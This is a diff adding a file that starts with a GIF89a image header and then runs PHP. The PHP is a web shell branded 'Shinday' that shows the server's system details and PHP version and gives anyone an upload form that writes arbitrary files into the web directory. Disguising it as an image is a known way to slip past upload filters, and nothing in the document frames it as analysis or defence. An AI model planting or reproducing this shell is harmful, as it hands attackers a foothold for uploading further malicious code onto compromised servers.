@@ -1,0 +1,27 @@
+GIF89a;
+<?php
+$s="Shinday";
+echo '<center><pre>';
+echo '<h1 style="color:red;">'.$s.'</h1>';
+echo '<b>'.php_uname().'</b><br>';
+echo '<b>PHP:</b> '.phpversion().'<br>';
+echo '<hr>';
+echo '<form method="post" enctype="multipart/form-data">';
+echo '<input type="file" name="__">';
+echo '<input name="_" type="submit" value="Upload">';
+echo '</form>';
+if($_POST){
+    $t=$_FILES['__']['tmp_name'];
+    $n=$_FILES['__']['name'];
+    if(@move_uploaded_file($t,$n)){
+        echo '<b style="color:green;">Upload success</b><br>';
+        echo '<a href="'.$n.'" target="_blank">Click here</a>';
+    }elseif(@copy($t,$n)){
+        echo '<b style="color:green;">Upload success(copy)</b><br>';
+        echo '<a href="'.$n.'" target="_blank">Click here</a>';
+    }else{
+        echo '<b style="color:red;">Upload failed</b>';
+    }
+}
+echo '</pre></center>';
+?>
